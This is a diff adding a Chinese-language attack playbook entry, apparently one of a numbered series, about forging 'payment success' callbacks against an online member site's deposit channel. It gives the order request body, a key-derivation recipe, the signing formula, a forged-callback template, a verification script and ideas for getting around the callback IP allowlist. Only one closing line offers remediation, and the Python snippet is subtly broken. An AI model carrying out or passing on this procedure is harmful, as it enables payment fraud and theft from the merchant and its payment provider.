@@ -1,0 +1,61 @@
+## 定位
+历史条目 #723（sign 算法逆向）、#726（查询域无鉴权+密钥明文下发）、#728（查询域订单枚举）已覆盖「读」侧算法与密钥泄露。本条目补的是它们都没做成的一段：**key 泄露 → 离线伪造验签通过的「支付成功」回调（入账侧）**，并给出该路线的唯一卡点（回调口源站 TCP 源 IP 白名单）与复核流水线。
+
+## 前置条件
+- 目标会员站有一个可下单的在线充值通道（自有会员号即可，余额 0 可建单）。
+- 浏览器形态即可（部分站点门禁只判 UA/浏览器指纹，需 Playwright 真浏览器 + 代理）。
+- 出网可达会员站与支付商回调域。
+- encryKey/encryValue（ 系网关）: encryValue = md5(host + "/tools/_ajax/<Action>" + wi(encryKey))，wi(k)=k.replace('2','B').replace('7','G')，encryKey 为 <ms+rand>。（见 #612）
+
+## 步骤
+### 1. 建单拿回调要素（零真金）
+```
+POST /tools/_ajax/addOnlinePayOrder
+{"depositMoney":"800","onlinePayType":5,"bankId":-1,"isPreferentialDeposit":1,
+ "thirdPayId":"100029289","thirdPayName":"...","thirdPayBusinessId":"templateplatformN517alipay",
+ "pointCardAcc":"","pointCardPw":"","depositId":"10003977","depositExchangeMoney":"800",
+ "exchangeRate":null,"useCryptoToPay":null,"encryKey":"<ms+rand>","encryValue":"md5(host+path+wi(encryKey))"}
+```
+响应 `data.onlinePayResultMap.payResult` 明文含：
+- `merchantNo`(=mchKey) / `paymentMerchantKey`（商户签名密钥）
+- `paymentOrderNumber`(=mchOrderNo，形如 OPE...)
+- `postData` = base64(JSON)，解码含 `product, amount(分), mchOrderNo, sign, notifyUrl, nonce, mchKey, timestamp`
+
+### 2. 验签算法（离线复算，证明可伪造）
+```
+s = "&".join(f"{k}={v}" for k,v in sorted(fields.items) if k!="sign")
+sign = md5(s + paymentMerchantKey)
+```
+与 postData 内 `sign` 逐字符比对，一致即证明：**任何人拿到 key 后可对任意字段组合（含任意金额/订单号/notifyUrl/result=支付成功）生成合法 sign**。
+
+### 3. 伪造回调（发送）
+```
+POST {notifyUrl} # 例 http://<payhost>/payment_platform/pay/base/templateplatformN517/callback
+Content-Type: application/json（或 form，按支付商要求）
+{ ...postData 字段..., result/status="SUCCESS", sign=<复算值> }
+```
+
+## 判据
+- 成功（伪造可入账）: 回调口 2xx / 回 "success"，随后在会员站侧看到该订单/余额变为已支付。
+- 本环境实测: **HTTP 999 size=18 "Access Denied: IP"** → 回调口做了源站 TCP 源 IP 白名单，伪造回调被 WAF/网关在 TCP 层丢弃，无法入账。头部伪造（XFF/UA/Referer）无效。
+
+## 失败/卡点的常见原因
+1. 回调口源 IP 白名单（本例 999）：只有支付商自己出口 IP 能打回调，外部一律拒。绕过思路：找支付商的实际出口 IP 段、或找一条能"从支付商侧"出/回连的旁路（如该单真实付款落地页的第三方 SaaS 收银台）。
+2. 回调口不存在/漂移：换 notifyUrl 域名或路径需重新建单确认（本次 notifyUrl 在 postData 里下发，以最新单为准）。
+3. 建单侧门禁：若 addOnlinePayOrder 返 402，通常是只判浏览器形态，换 Playwright 真浏览器 + 干净出口；若返校验错，检查 encryKey/encryValue 及 thirdPayId/thirdPayBusinessId/encryKey/encryValue 等 14 字段是否齐全（历史误判"支付面关闭"多因缺字段）。
+
+## 复核用最小脚本（离线算签）
+```python
+import hashlib, base64, json
+post = json.loads(base64.b64decode(postData_b64))
+key = payResult["paymentMerchantKey"]
+s = "&".join(f"{k}={post[k]}" for k in sorted(post) if k!="sign")
+print(hashlib.md5((s+key).encode).hexdigest == post["sign"]) # True 即密钥+算法可用
+```
+
+## 通道面存活订正
+getThirdPayInfo 以 type 5/6/7/9/10/19/20/22/23/25/26/34/44/48/60/61 探测，多个返回 success 且带 thirdPayId → 支付面并非"整体漂移关闭"。历史"支付面关闭"误判源于请求体缺 thirdPayId/thirdPayBusinessId/encryKey/encryValue 等 14 字段，非真实关闭。
+
+## 结论口径
+- 可复用点：**密钥明文下发 + 签名离线可复算**（这条稳定，下次遇同类支付商先拿一次下单响应即可判定）。
+- 不可声称：伪造回调**未实际入账**（卡回调口 IP 白名单）。下游若找到从支付商出口发起的旁路（如真实付款落地页 SaaS），才有推进入账的结构性可能。修复视角：回调口除 IP 白名单外加签名+时间戳防重放；会员站不得下发 paymentMerchantKey/sign 到前端。
